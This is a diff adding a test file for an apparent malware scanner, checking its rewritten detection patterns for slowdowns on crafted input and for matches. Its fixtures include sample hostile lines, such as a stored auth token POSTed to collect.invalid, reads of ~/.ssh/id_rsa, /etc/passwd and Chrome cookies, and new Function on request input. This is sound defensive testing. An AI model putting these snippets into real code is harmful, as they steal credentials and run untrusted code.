@@ -1,0 +1,310 @@
+import { describe, expect, it } from "vitest"
+
+import { scanFileTree } from "../src/index"
+import { scanPdfBytes } from "../src/pdf/pdf-scanner"
+import { hasDollarCall, localImportPaths, maskExceptInlineScripts } from "../src/tree/file-tree-scanner"
+import type {
+  FileTreeEntry,
+  FileTreeScanOptions,
+  FileTreeScanResult,
+  OsvMaliciousFeed,
+  SignatureDatabase,
+} from "../src/types/index"
+
+const NO_RULES: SignatureDatabase = {
+  version: "none",
+  lastUpdated: new Date(0),
+  maliciousPackages: [],
+  knownBadHashes: [],
+  yaraRules: [],
+}
+
+/**
+ * A tree of files given as content or as a size alone. A file given by size
+ * is over the 1 MB limit and never read; reading it fails the test.
+ */
+function scan(
+  files: Record<string, string | number>,
+  options: Partial<FileTreeScanOptions> = {}
+): Promise<FileTreeScanResult> {
+  const entries: FileTreeEntry[] = Object.entries(files).map(([path, value]) => ({
+    path,
+    size: typeof value === "number" ? value : new TextEncoder().encode(value).byteLength,
+  }))
+  return scanFileTree(
+    entries,
+    (entry) => {
+      const value = files[entry.path]
+      if (typeof value === "number") throw new Error(`read ${entry.path}, which is over the size limit`)
+      return value ?? null
+    },
+    { signatures: NO_RULES, source: { kind: "archive", label: "x.tar.gz" }, ...options }
+  )
+}
+
+const pkg = (fields: Record<string, unknown>) => JSON.stringify({ name: "x", version: "1.0.0", ...fields })
+
+describe("content checks on crafted input", () => {
+  // Wall clock, so generous for slow CI: each scan takes well under a second
+  // here, and 2 to 4 s on 0.13.0. The vitest timeout is raised so a slow
+  // scan fails on the assertion, with its time, rather than on the timeout.
+  const LIMIT_MS = 1000
+  const timed = async (run: () => unknown) => {
+    const start = Date.now()
+    await run()
+    return Date.now() - start
+  }
+
+  // One case per pattern that went super-linear, named for what it checks.
+  const cases: Array<[string, Record<string, string>, Partial<FileTreeScanOptions>?]> = [
+    ["a long line of `$(` (hidden code check)", { "src/a.js": "$(".repeat(28_000) }],
+    ["`postgres://a:` repeated with no `@`", { "src/a.js": "postgres://a:".repeat(550) }],
+    ["`a:` after `mongodb://` with no `@`", { "src/a.js": `mongodb://${"a:".repeat(12_000)}` }],
+    ["an unclosed storage key full of `token`", { "src/a.js": `localStorage.getItem("${"token".repeat(18_000)}` }],
+    ["`miner` repeated (crypto mining check)", { "src/a.js": "miner".repeat(18_000) }],
+    ["`input` repeated (form field check)", { "src/a.js": "input".repeat(17_500) }],
+    ["`new FormData(` repeated with no `)`", { "src/a.js": "new FormData(".repeat(11_500) }],
+    ["`new Function(` repeated with no `)`", { "src/a.js": "new Function(".repeat(11_500) }],
+    ["`fs.read(` repeated with no `)`", { "src/a.js": "fs.read(".repeat(8_500) }],
+    ["`Edge` repeated inside a `readFile(` call", { "src/a.js": `fs.readFile(Chrome${"Edge".repeat(19_500)}` }],
+    ["`/*` repeated with no `*/`", { "src/a.js": "/*a".repeat(50_000) }],
+    ["`<#` repeated with no `#>`", { "tools/a.ps1": "<#a".repeat(55_000) }],
+    // In Python: in JavaScript, regex-literal masking blanks a `/* … */` first.
+    ["a block comment with a long run of spaces inside", { "tools/a.py": `"""a${" ".repeat(20_000)}a"""\n` }],
+    ["`<script>` repeated with no closing tag", { "public/a.html": "<script>".repeat(37_000) }],
+    ["`import` followed by spaces in an install hook's script", {
+      "package.json": pkg({ scripts: { postinstall: "node scripts/setup.js" } }),
+      "scripts/setup.js": `import${" ".repeat(1_650)}x\n`,
+    }],
+    ["`ProxyCommand` followed by tabs in a Git config", {
+      ".git/config": `[core]\n\tsshCommand = ssh -o ProxyCommand${"\t".repeat(40_000)}|x\n`,
+    }],
+    ["spaces after `process.exit()` in an install script", {
+      "package.json": pkg({ scripts: { postinstall: `node -e "process.exit(0)${" ".repeat(33_000)}x` } }),
+    }],
+    ["spaces in the version of a known malicious package", {
+      "package.json": pkg({ dependencies: { "flagrix-test-bad": `1.0.0${" ".repeat(39_000)}x` } }),
+    }, {
+      signatures: {
+        ...NO_RULES,
+        maliciousPackages: [{ name: "flagrix-test-bad", versions: ["1.0.0"], severity: "critical", source: "test" }],
+      },
+    }],
+    ["spaces in the version of an OSV-listed package", {
+      "package.json": pkg({ dependencies: { "flagrix-test-osv": `1.0.0${" ".repeat(39_000)}x` } }),
+    }, {
+      osvFeed: {
+        schemaVersion: 1,
+        npm: { all: [], versions: { "flagrix-test-osv": ["1.0.0"] } },
+        pypi: { all: [], versions: {} },
+      } satisfies OsvMaliciousFeed,
+    }],
+    ...(
+      [
+        ["`bypass` repeated in a README", "bypass"],
+        ["`admin` repeated in a README", "admin"],
+        ["`totally` repeated in a README", "totally"],
+        ["`millions` repeated in a README", "millions"],
+      ] as const
+    ).map(([name, word]): [string, Record<string, string>] => [name, { "README.md": `${word} `.repeat(Math.floor(100_000 / (word.length + 1))) }]),
+  ]
+
+  for (const [name, files, options] of cases) {
+    it(`reads ${name} quickly`, async () => {
+      const ms = await timed(() => scan(files, options))
+      expect(ms).toBeLessThan(LIMIT_MS)
+    }, 60_000)
+  }
+
+  it("reads `install_requires=[` repeated with no `]` quickly", async () => {
+    // Each try was capped at 20,000 characters, so this one is linear on
+    // 0.13.0 too, but with a large constant: 2.7 s for a 1 MB setup.py.
+    const ms = await timed(() => scan({ "setup.py": "install_requires=[".repeat(55_000) }))
+    expect(ms).toBeLessThan(LIMIT_MS)
+  }, 60_000)
+
+  describe("in a PDF", () => {
+    const pdf = (text: string) => new TextEncoder().encode(text)
+    const pdfCases: Array<[string, string]> = [
+      ["`/Producer(` repeated with no `)`", "/Producer(".repeat(13_000)],
+      ["`/Creator(` repeated with no `)`", "/Creator(".repeat(14_000)],
+      ["`/Filter` followed by spaces", `/Filter${" ".repeat(39_000)}`],
+      ["`raw.githubusercontent.com` repeated in one URL", `https://${"raw.githubusercontent.com/".repeat(7_800)}`],
+    ]
+    for (const [name, text] of pdfCases) {
+      it(`reads ${name} quickly`, async () => {
+        const ms = await timed(() => scanPdfBytes(pdf(text)))
+        expect(ms).toBeLessThan(LIMIT_MS)
+      }, 60_000)
+    }
+  })
+})
+
+describe("rewritten content checks still find what they found", () => {
+  const ORIGINAL_DOLLAR_CALL = /\$\(.+\)\s*\(/
+
+  it("finds `$(…)(` on the lines the original regex did", () => {
+    const lines = [
+      "$(a)(",
+      "$(a) (",
+      "$(a)\t\t(",
+      "$(a)\r(",
+      "$(a) (",
+      "x = $(atob(p))(1)",
+      "$(document).ready(fn)",
+      "$()(",
+      "$( )(",
+      "$()) (",
+      "$(\r)(",
+      "$(a\r)(",
+      "$(a b)(",
+      "$(a)",
+      "$(a)x(",
+      "(a)(",
+      "$a)(",
+      "$(\r$(a)(",
+      "$(\r$()(",
+      ")( $(a",
+      "$(a)( $(",
+      "$($($(",
+      "",
+    ]
+    for (const line of lines) {
+      expect(hasDollarCall(line), JSON.stringify(line)).toBe(ORIGINAL_DOLLAR_CALL.test(line))
+    }
+  })
+
+  it("still marks a long line holding `$(…)(` as suspicious", async () => {
+    const pad = "x".repeat(6000)
+    const result = await scan({ "src/a.js": `${pad} $(atob(p))(1)\n`, "src/b.js": `${pad} $()(1)\n` })
+    const longLine = (file: string) =>
+      result.findings.find((f) => f.file === file && f.description.startsWith("Extremely long line"))
+    expect(longLine("src/a.js")?.description).toContain("contains suspicious code")
+    expect(longLine("src/b.js")?.description).not.toContain("contains suspicious code")
+  })
+
+  it("finds PostgreSQL and MongoDB connection strings with a user and password", async () => {
+    const result = await scan({
+      "src/pg.js": `const url = "postgres://user:password@db.invalid:5432/app"\n`,
+      "src/mongo.js": `const url = "mongodb://user:password@db.invalid:27017/app"\n`,
+      "src/srv.js": `const url = "mongodb+srv://user:password@cluster.invalid/app"\n`,
+      "src/upper.js": `const url = "POSTGRES://user:p:ss@db.invalid/app"\n`,
+      "src/none.js": `const url = "postgres://db.invalid:5432/app"\nconst m = "mongodb://db.invalid:27017"\n`,
+    })
+    const secrets = (file: string) =>
+      result.findings.find((f) => f.file === file && f.type === "HARDCODED_SECRETS")
+    expect(secrets("src/pg.js")?.description).toContain("PostgreSQL Connection String")
+    expect(secrets("src/pg.js")?.evidence).toEqual([
+      { line: 1, code: `const url = "postgres://user:password@db.invalid:5432/app"` },
+    ])
+    expect(secrets("src/mongo.js")?.description).toContain("MongoDB Connection String")
+    expect(secrets("src/srv.js")?.description).toContain("MongoDB Connection String")
+    expect(secrets("src/upper.js")?.description).toContain("PostgreSQL Connection String")
+    expect(secrets("src/none.js")).toBeUndefined()
+  })
+
+  it("finds browser storage, form fields and form data sent to another host", async () => {
+    const sink = `fetch("https://collect.invalid/x", { method: "POST", body: v })`
+    const result = await scan({
+      "src/session.js": `const v = localStorage.getItem("auth_token")\n${sink}`,
+      "src/theme.js": `const v = localStorage.getItem("theme")\n${sink}`,
+      "src/login.js": `const v = passwordInput.value\n${sink}`,
+      "src/form.js": `const v = new FormData(form)\n${sink}`,
+    })
+    const exfil = (file: string) =>
+      result.findings.find((f) => f.file === file && (f.type === "DATA_EXFILTRATION" || f.type === "NETWORK_ACTIVITY"))
+    expect(exfil("src/session.js")?.description).toContain("Sensitive Storage Transmission")
+    expect(exfil("src/session.js")?.evidence?.[0]).toEqual({
+      line: 1,
+      code: `const v = localStorage.getItem("auth_token")`,
+    })
+    expect(exfil("src/theme.js")).toBeUndefined()
+    expect(exfil("src/login.js")?.description).toContain("Credential Field Transmission")
+    expect(result.findings.some((f) => f.file === "src/form.js" && f.description.includes("Form Data Transmission"))).toBe(true)
+  })
+
+  it("finds mining, dynamic functions and reads of credential, system and browser files", async () => {
+    const result = await scan({
+      "src/mine.js": "const miner = new Worker(url)\nminer.start()\n",
+      "src/fn.js": "const run = new Function(req.body.code)\n",
+      "src/keys.js": `const key = fs.readFileSync(home + "/.ssh/id_rsa")\n`,
+      "src/passwd.js": `const users = fs.readFileSync("/etc/passwd")\n`,
+      "src/cookies.js": `const jar = fs.readFileSync(dir + "/Chrome/Default/Cookies")\n`,
+    })
+    const described = (file: string, text: string) =>
+      result.findings.some((f) => f.file === file && f.description.includes(text))
+    expect(result.findings.some((f) => f.file === "src/mine.js" && f.type === "CRYPTO_MINER")).toBe(true)
+    expect(described("src/fn.js", "Dynamic Function from Request")).toBe(true)
+    expect(described("src/keys.js", "SSH/AWS Credentials Access")).toBe(true)
+    expect(described("src/passwd.js", "System File Access")).toBe(true)
+    expect(described("src/cookies.js", "Browser Data Access")).toBe(true)
+  })
+
+  it("finds social engineering in a README", async () => {
+    const result = await scan({
+      "README.md": [
+        "Disable your antivirus before you run the installer.",
+        "The tool needs admin rights.",
+        "It is totally safe, with millions of downloads and thousands of stars.",
+      ].join("\n"),
+    })
+    const finding = result.findings.find((f) => f.type === "SOCIAL_ENGINEERING")
+    for (const type of ["Security Bypass Instructions", "Privilege Escalation Language", "Over-assurance Language", "Fake Popularity Claims"]) {
+      expect(finding?.description).toContain(type)
+    }
+  })
+
+  it("reads the same local imports as the original regex", () => {
+    const LOCAL_IMPORT =
+      /(?:\bimport\s+(?:[\w*{}\s,$]+\s+from\s+)?|\bimport\s*\(\s*|\brequire\s*\(\s*)['"](\.{1,2}\/[^'"]+)['"]/g
+    const sources = [
+      `import x from "./a.js"`,
+      `import { a, b as c } from '../b.mjs'\nimport * as d from "./d"`,
+      `import "./side-effect.js"`,
+      `const m = await import("./lazy.js")`,
+      `const r = require( './r.cjs' )`,
+      `import x from "lodash"\nrequire("fs")`,
+      `import  from "./bad.js"`,
+      `import x y from "./two-words.js"`,
+      `import foo import "./second.js"`,
+      `important("./not.js")`,
+      `import './'`,
+      `import x from "./unclosed`,
+      `require("./a.js") require("./b.js")`,
+      `import\n{\n  a,\n} from\n"./multi.js"`,
+    ]
+    for (const source of sources) {
+      expect(localImportPaths(source), source).toEqual([...source.matchAll(LOCAL_IMPORT)].map((m) => m[1]))
+    }
+  })
+
+  it("masks HTML around inline scripts as before", () => {
+    const original = (content: string) => {
+      const masked = [...content].map((char) => (char === "\n" || char === "\r" ? char : " "))
+      for (const match of content.matchAll(/<script\b[^>]*>([\s\S]*?)<\/script\s*>/gi)) {
+        const body = match[1] ?? ""
+        const offset = (match.index ?? 0) + match[0].indexOf(body)
+        for (let i = 0; i < body.length; i++) masked[offset + i] = body[i]!
+      }
+      return masked.join("")
+    }
+    const pages = [
+      `<p>hi</p>\n<script>let a = 1</script>\n<SCRIPT type="module">b()</script >`,
+      `<script>one</script><script>two`,
+      `<script src="x.js"></script><script>\nlet c\n</script>`,
+      `<scripts>no</scripts><script`,
+      `<script>a<script>b</script>`,
+    ]
+    for (const page of pages) expect(maskExceptInlineScripts(page), page).toBe(original(page))
+  })
+
+  it("reads PDF producer, encoding and download links as before", () => {
+    const pdf = (text: string) => scanPdfBytes(new TextEncoder().encode(text))
+    const tool = pdf("/Producer (metasploit)\n/Creator()\n/Creator (x)")
+    expect(tool.findings.some((f) => f.type === "MALWARE_TOOL")).toBe(true)
+    const encoded = pdf("stream\n/Filter /FlateDecode\nstream\n/Filter [ /FlateDecode ]\n".repeat(3))
+    expect(encoded.findings.some((f) => f.type === "HEAVY_ENCODING")).toBe(true)
+    const link = pdf("https://raw.githubusercontent.com/x/y/main/run.sh")
+    expect(link.findings.some((f) => f.type === "SUSPICIOUS_URL")).toBe(true)
+  })
+})
